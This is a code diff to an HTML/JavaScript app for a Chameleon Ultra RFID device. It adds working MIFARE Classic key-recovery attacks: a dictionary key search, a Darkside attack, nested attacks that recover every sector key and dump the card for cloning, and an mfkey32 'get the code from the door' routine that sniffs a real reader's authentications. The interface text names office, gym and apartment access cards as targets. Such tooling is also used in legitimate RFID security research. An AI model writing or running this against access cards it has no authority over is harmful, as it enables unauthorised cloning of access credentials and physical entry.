@@ -266,14 +266,22 @@
       <div id="eraseBusy"></div>
     </div></div>
     <div class="shell reveal hidden" id="mfBox"><div class="core">
-      <span class="eyebrow">MIFARE Classic</span>
-      <h2 style="font-family:'Space Grotesk';font-size:18px;margin:4px 0 2px;">Recover keys &amp; dump</h2>
-      <p class="hint" style="margin-top:4px;">Tries the common factory keys on every sector, then reads everything it can unlock.</p>
-      <button class="ghost big" id="mfDumpBtn" style="margin-top:12px;">Read full card</button>
+      <span class="eyebrow">Tap card</span>
+      <h2 style="font-family:'Space Grotesk';font-size:18px;margin:4px 0 2px;">Read this card</h2>
+      <p class="hint" style="margin-top:4px;">First it tries the common codes and reads everything it can. If some parts are locked with a custom code, the “Crack” button appears.</p>
+      <button class="ghost big" id="mfDumpBtn" style="margin-top:12px;">Read this card</button>
       <div class="banner" id="mfBanner"></div>
       <div id="mfBusy"></div>
+      <button class="hidden" id="mfCrackBtn" style="margin-top:12px;"><span>🔓 Crack this card’s code</span></button>
       <pre class="dump hidden" id="mfDump"></pre>
       <button class="hidden" id="mfSaveBtn" style="margin-top:10px;">Save this card</button>
+    </div></div>
+    <div class="shell reveal"><div class="core">
+      <span class="eyebrow">Advanced</span>
+      <h2 style="font-family:'Space Grotesk';font-size:18px;margin:4px 0 2px;">Get a card’s code from its door</h2>
+      <p class="hint" style="margin-top:4px;">Use this when you can hold the Chameleon up to the <b>real reader</b> a tap-card opens. Load that card onto a slot first, then start this and tap it on the reader a few times — it learns the code from the door itself. Works on the common tap-cards (office, gym, apartment), not high-security ones.</p>
+      <button class="ghost big" id="snoopBtn" style="margin-top:12px;">🪤 Get the code from the door</button>
+      <div class="banner" id="snoopBanner"></div>
     </div></div>
   </section>
 
@@ -349,6 +357,7 @@ var FreqType=CU.FreqType||{HF:0,LF:1};
 var TagType=CU.TagType||{};
 var HidProxFormat=CU.HidProxFormat||{H10301:1};
 var Mf1KeyType=CU.Mf1KeyType||{KEY_A:0x60,KEY_B:0x61};
+var DarksideStatus=CU.DarksideStatus||{OK:0,CANT_FIX_NT:1,LUCKY_AUTH_OK:2,NO_NAK_SENT:3,TAG_CHANGED:4};
 var AnimationMode=CU.AnimationMode||null;
 var Crypto1=window.Crypto1||CU.Crypto1||null;
 function en(e,v){for(var k in e){if(e[k]===v)return k;}return null;}
@@ -491,7 +500,7 @@ function readCard(){
       var rows=[["UID",uid],["SAK",sak],["ATQA",atqa]];if(ats)rows.push(["ATS",ats]);
       if(isClassic){var size=sak==="18"?"4K":sak==="09"?"Mini":"1K";
         out.push({ok:true,title:"MIFARE Classic "+size,sub:"13.56 MHz",rows:rows,note:"Use “Recover keys & dump” below to copy it."});
-        lastMf={uid:uid,atqa:atqa,sak:sak,size:size};$("#mfBox").classList.remove("hidden");$("#mfDump").classList.add("hidden");$("#mfSaveBtn").classList.add("hidden");clearB($("#mfBanner"));
+        lastMf={uid:uid,atqa:atqa,sak:sak,size:size};$("#mfBox").classList.remove("hidden");$("#mfDump").classList.add("hidden");$("#mfSaveBtn").classList.add("hidden");$("#mfCrackBtn").classList.add("hidden");clearB($("#mfBanner"));
       }else if(secure){out.push({ok:false,secure:true,title:"Encrypted card",sub:"DESFire / SEOS / MIFARE Plus",rows:rows,note:"This type is designed to be un-clonable."});}
       else{var ul=null;try{if(ultra.mfuDetectTagType){ul=await ultra.mfuDetectTagType();}}catch(e){}
         if(ul!=null){var uln=en(CU.NxpMfuType||{},ul)||"Ultralight / NTAG";
@@ -545,16 +554,16 @@ function mfDump(){
     var dumpHex=blocks.join("");var pretty="";for(var i=0;i<blocks.length;i++){pretty+=String(i).padStart(3," ")+"  "+blocks[i].replace(/(..)/g,"$1 ").trim()+"\n";}
     $("#mfDump").textContent=pretty;$("#mfDump").classList.remove("hidden");
     lastMf.blocks=blocks;lastMf.dumpHex=dumpHex;
-    if(okCount===total){banner($("#mfBanner"),"good","✅ Full card read — all "+total+" blocks recovered.");}
+    if(okCount===total){banner($("#mfBanner"),"good","✅ Full card read — all "+total+" blocks recovered.");$("#mfCrackBtn").classList.add("hidden");}
     else {
       var missing=total-okCount;
-      var added=addLaptop({uid:lastMf.uid,size:lastMf.size,reason:"locked-keys",missing:missing,total:total});
+      addLaptop({uid:lastMf.uid,size:lastMf.size,reason:"locked-keys",missing:missing,total:total});
       renderLaptop();
-      var note='<b>🖥️ This one’s a laptop job.</b><br>'+
-        (okCount>0?("Read "+okCount+" of "+total+" blocks. "):("None of the "+total+" blocks opened. "))+
-        "This card locks "+(okCount>0?"some":"its")+" sectors with a <b>custom secret key</b>, so your phone can’t finish it — your Mac has the muscle to crack it.";
-      note+=added?' Saved to your <b>Laptop to-do</b> on the Home screen.':' It’s already on your Laptop to-do.';
+      var note='<b>🔒 Some parts are locked with a custom code.</b><br>'+
+        (okCount>0?("Read "+okCount+" of "+total+" blocks. "):("None of the "+total+" blocks opened yet. "))+
+        "Tap <b>“🔓 Crack this card’s code”</b> below to try cracking it right here on your phone. If it can’t, it’s saved to your Laptop to-do as a backup.";
       banner($("#mfBanner"),okCount>0?"warn":"bad",note);
+      $("#mfCrackBtn").classList.remove("hidden");
     }
     if(okCount>0){$("#mfSaveBtn").classList.remove("hidden");}
   }catch(e){var f=friendly(e);banner($("#mfBanner"),"bad",f||"Read failed — see log.");log("mfdump "+(e&&e.message));}
@@ -562,6 +571,129 @@ function mfDump(){
 }
 $("#mfDumpBtn").onclick=mfDump;
 $("#mfSaveBtn").onclick=function(){promptSave({freq:"HF",kind:"mfclassic",mfclassic:{uid:lastMf.uid,atqa:lastMf.atqa,sak:lastMf.sak,size:lastMf.size,blocks:lastMf.blocks},label:"MIFARE "+lastMf.size+" "+lastMf.uid});};
+
+/* ---------- CRACK THE CODE (dictionary → darkside → nested) ---------- */
+function trailerBlk(s){return s<32?s*4+3:128+(s-32)*16+15;}
+function removeLaptopByUid(uid){saveLaptop(loadLaptop().filter(function(t){return t.uid!==uid;}));}
+function dedupKeys(arr){var seen={},out=[];for(var i=0;i<arr.length;i++){var h=arr[i].toString("hex");if(!seen[h]){seen[h]=1;out.push(arr[i]);}}return out;}
+async function keyWorks(block,keyType,key){try{return await ultra.cmdMf1CheckBlockKey({block:block,keyType:keyType,key:key});}catch(e){return false;}}
+async function readWithKeys(sectors,keyBufs){
+  var blocks=[],ok=0,total=0;
+  for(var s=0;s<sectors;s++){var bInS=(s<32)?4:16;
+    var res=null;try{res=await ultra.mf1ReadSectorByKeys(s,keyBufs);}catch(e){}
+    for(var bI=0;bI<bInS;bI++){total++;var hex="--------------------------------";
+      if(res&&res.data){var slice=res.data.subarray?res.data.subarray(bI*16,bI*16+16):res.data.slice(bI*16,bI*16+16);
+        if(slice&&slice.length===16&&(!res.success||res.success[bI]!==false)){hex=slice.toString("hex").toUpperCase();ok++;}}
+      blocks.push(hex);}
+  }
+  return {blocks:blocks,ok:ok,total:total};
+}
+function crackCard(btn){
+  if(busy||!ultra||!lastMf)return;
+  if(!ultra.cmdMf1AcquireNested||!Crypto1||!Crypto1.nested){banner($("#mfBanner"),"bad","This version can’t crack codes in the app yet — use the laptop for this one.");return;}
+  setBtnBusy(btn,true,"Cracking…");clearB($("#mfBanner"));
+  var sectors=lastMf.size==="4K"?40:lastMf.size==="Mini"?5:16;
+  $("#mfBusy").innerHTML=busyHTML("Looking for a way in…");
+  (async function(){try{
+    await ensureReader();
+    var allKeys=mfKeyBufs();
+    /* 1. find a foothold working key on any sector (dictionary) */
+    var known=null;
+    for(var s=0;s<sectors&&!known;s++){var tb=trailerBlk(s);
+      for(var ai=0;ai<allKeys.length&&!known;ai++){
+        if(await keyWorks(tb,Mf1KeyType.KEY_A,allKeys[ai]))known={block:tb,key:allKeys[ai],keyType:Mf1KeyType.KEY_A};
+        else if(await keyWorks(tb,Mf1KeyType.KEY_B,allKeys[ai]))known={block:tb,key:allKeys[ai],keyType:Mf1KeyType.KEY_B};
+      }
+    }
+    /* 2. no foothold → Darkside on block 0 */
+    if(!known&&ultra.cmdMf1AcquireDarkside){
+      $("#mfBusy").innerHTML=busyHTML("Working out the first code (this part can take a minute)…");
+      try{
+        var dkey=await Crypto1.darkside(
+          async function(attempt){var acq=await ultra.cmdMf1AcquireDarkside(0,Mf1KeyType.KEY_A,attempt===0);
+            if(acq.status===DarksideStatus.LUCKY_AUTH_OK)throw new Error("lucky");
+            if(acq.status!==DarksideStatus.OK)throw new Error("not vulnerable");return acq;},
+          async function(k){return await keyWorks(0,Mf1KeyType.KEY_A,k);}
+        );
+        known={block:0,key:dkey,keyType:Mf1KeyType.KEY_A};allKeys.push(dkey);
+      }catch(e){log("darkside "+(e&&e.message));}
+    }
+    if(!known){banner($("#mfBanner"),"bad","Couldn’t find a way into this card here — it’s a tough one. Try “Get the code from the door”, or use the laptop. (Still saved to your Laptop to-do.)");$("#mfBusy").innerHTML="";setBtnBusy(btn,false);return;}
+    /* 3. nested: use the known key to recover every sector’s key A and B */
+    var dist=null;try{dist=await ultra.cmdMf1TestNtDistance({block:known.block,keyType:known.keyType,key:known.key});}catch(e){log("ntdist "+(e&&e.message));}
+    for(var s2=0;s2<sectors;s2++){var tb2=trailerBlk(s2);
+      for(var kt=0;kt<2;kt++){var keyType=kt===0?Mf1KeyType.KEY_A:Mf1KeyType.KEY_B;
+        var have=false;for(var ci0=0;ci0<allKeys.length;ci0++){if(await keyWorks(tb2,keyType,allKeys[ci0])){have=true;break;}}
+        if(have)continue;
+        if(!dist)continue;
+        $("#mfBusy").innerHTML=busyHTML("Unlocking area "+(s2+1)+" of "+sectors+"…");
+        try{
+          var atks=await ultra.cmdMf1AcquireNested({block:known.block,keyType:known.keyType,key:known.key},{block:tb2,keyType:keyType});
+          var cands=Crypto1.nested({uid:dist.uid,dist:dist.dist,atks:atks})||[];
+          for(var ci=0;ci<cands.length;ci++){if(await keyWorks(tb2,keyType,cands[ci])){allKeys.push(cands[ci]);break;}}
+        }catch(e){log("nested s"+s2+" "+(e&&e.message));}
+      }
+    }
+    /* 4. read the whole card with everything we found */
+    allKeys=dedupKeys(allKeys);
+    $("#mfBusy").innerHTML=busyHTML("Reading the whole card…");
+    var out=await readWithKeys(sectors,allKeys);
+    var pretty="";for(var i=0;i<out.blocks.length;i++){pretty+=String(i).padStart(3," ")+"  "+out.blocks[i].replace(/(..)/g,"$1 ").trim()+"\n";}
+    $("#mfDump").textContent=pretty;$("#mfDump").classList.remove("hidden");
+    lastMf.blocks=out.blocks;lastMf.dumpHex=out.blocks.join("");
+    if(out.ok===out.total){
+      banner($("#mfBanner"),"good","🎉 Cracked it! Got the code and read the whole card. Tap “Save this card”, then you can clone it or load it onto a slot.");
+      $("#mfCrackBtn").classList.add("hidden");removeLaptopByUid(lastMf.uid);renderLaptop();
+    }else if(out.ok>0){
+      banner($("#mfBanner"),"warn","Got most of it — read "+out.ok+" of "+out.total+" blocks. A few areas stayed locked; what’s read can still be saved. The rest may need the laptop.");
+    }else{
+      banner($("#mfBanner"),"bad","Couldn’t crack this one here — it’s a tough card. Try “Get the code from the door”, or use the laptop.");
+    }
+    $("#mfSaveBtn").classList.remove("hidden");
+  }catch(e){var f=friendly(e);banner($("#mfBanner"),"bad",f||"Cracking failed — see the log.");log("crack "+(e&&e.message));}
+  finally{setBtnBusy(btn,false);$("#mfBusy").innerHTML="";}})();
+}
+$("#mfCrackBtn").onclick=function(){crackCard($("#mfCrackBtn"));};
+
+/* ---------- GET THE CODE FROM THE DOOR (mfkey32) ---------- */
+function startSnoop(){
+  if(busy||!ultra)return;
+  if(!ultra.cmdMf1SetDetectionEnable||!Crypto1||!Crypto1.mfkey32v2){banner($("#snoopBanner"),"bad","This version can’t do the door method in the app yet — use the laptop / official app for this one.");return;}
+  sheet('<h3>Get the code from the door</h3>'+
+    '<p>1&nbsp;· Load the card onto a slot first (Cards → open it → “Load onto a slot”).<br>2&nbsp;· Tap “Start”, then hold the Chameleon flat on the real reader 3–4 times.<br>3&nbsp;· Tap “Check for the code”.</p>'+
+    '<button id="snoopGo">Start listening</button>'+
+    '<div class="banner" id="snoopSheetB"></div><div id="snoopSheetBusy"></div>'+
+    '<button class="ghost" id="snoopClose" style="margin-top:10px;">Close</button>');
+  $("#snoopClose").onclick=function(){(async function(){try{await ultra.cmdMf1SetDetectionEnable(false);}catch(e){}})();closeSheet();};
+  $("#snoopGo").onclick=function(){(async function(){
+    try{await ultra.cmdMf1SetDetectionEnable(true);try{await ultra.cmdChangeDeviceMode(DeviceMode.TAG);devMode=DeviceMode.TAG;}catch(e){}}catch(e){log("snoop on "+(e&&e.message));}
+    banner($("#snoopSheetB"),"info","👂 Listening. Now hold the Chameleon on the reader a few times, then tap “Check for the code”.");
+    var go=$("#snoopGo");go.outerHTML='<button id="snoopCheck">Check for the code</button>';
+    $("#snoopCheck").onclick=function(){checkSnoop($("#snoopCheck"));};
+  })();};
+}
+function checkSnoop(btn){
+  setBtnBusy(btn,true,"Checking…");var bn=$("#snoopSheetB");
+  (async function(){try{
+    var count=0;try{count=await ultra.cmdMf1GetDetectionCount();}catch(e){}
+    if(!count){banner(bn,"warn","Nothing captured yet. Hold it flat on the reader a few more times, then tap Check again.");setBtnBusy(btn,false);return;}
+    var logs=[];try{logs=await ultra.cmdMf1GetDetectionLogs(0)||[];}catch(e){}
+    var groups={};logs.forEach(function(l){var kk=l.uid.toString("hex")+"-"+l.block+"-"+(l.isKeyB?1:0);(groups[kk]=groups[kk]||[]).push(l);});
+    var recovered=[];
+    Object.keys(groups).forEach(function(kk){var g=groups[kk];if(g.length>=2){
+      try{var key=Crypto1.mfkey32v2({uid:g[0].uid,nt0:g[0].nt,nr0:g[0].nr,ar0:g[0].ar,nt1:g[1].nt,nr1:g[1].nr,ar1:g[1].ar});
+        var h=key.toString("hex").toUpperCase();recovered.push({block:g[0].block,keyType:g[0].isKeyB?"B":"A",key:h});}catch(e){log("mfkey32 "+(e&&e.message));}
+    }});
+    if(!recovered.length){banner(bn,"warn","Caught "+count+" taps, but need two matching ones from the SAME card. Tap the reader a couple more times, then Check again.");setBtnBusy(btn,false);return;}
+    recovered.forEach(function(r){if(!/^0+$/.test(r.key)&&MF_KEYS.indexOf(r.key)<0)MF_KEYS.push(r.key);});
+    var html="🎉 Got it! The reader’s code"+(recovered.length>1?"s":"")+":<br>"+recovered.map(function(r){return '• Area '+Math.floor(r.block/4)+' (key '+r.keyType+'): <b class="mono">'+esc(r.key)+'</b>';}).join("<br>");
+    html+="<br><br>Now read that same card again and tap <b>“Read this card”</b> — these codes are added, so it should unlock.";
+    banner(bn,"good",html);
+    try{await ultra.cmdMf1SetDetectionEnable(false);}catch(e){}
+  }catch(e){var f=friendly(e);banner(bn,"bad",f||"Check failed — see the log.");log("snoopcheck "+(e&&e.message));}
+  finally{setBtnBusy(btn,false);}})();
+}
+var _snoop=$("#snoopBtn");if(_snoop)_snoop.onclick=startSnoop;
 
 /* ---------- SAVE / CARDS ---------- */
 function promptSave(card){
@@ -598,7 +730,7 @@ function renderLaptop(){
       '<button class="ghost sm" data-done="'+t.id+'" style="width:auto;">Done</button></div>';
   }).join("");
   host.innerHTML='<h2 class="sec" style="color:var(--warn)">🖥️ Laptop to-do</h2>'+
-    '<div class="shell"><div class="core"><p class="hint" style="margin:0 0 12px;">These cards are locked with a custom secret key — only your Mac can crack them. On the Mac, open the project folder and run <span class="mono">./cu</span>, then use the MIFARE key-recovery (darkside / nested). Tap <b>Done</b> once you’ve cracked a card.</p>'+rows+'</div></div>';
+    '<div class="shell"><div class="core"><p class="hint" style="margin:0 0 12px;">These cards are locked with a custom code. <b>Try cracking them on your phone first:</b> go to Read → scan the card → tap “🔓 Crack this card’s code”. If that can’t get in, the laptop can — run <span class="mono">./cu</span> on the Mac. Tap <b>Done</b> once a card is sorted.</p>'+rows+'</div></div>';
   $$("#laptopTodo [data-done]").forEach(function(b){b.onclick=function(){removeLaptop(b.dataset.done);renderLaptop();toast("Cleared from to-do");};});
 }
 function renderCards(){
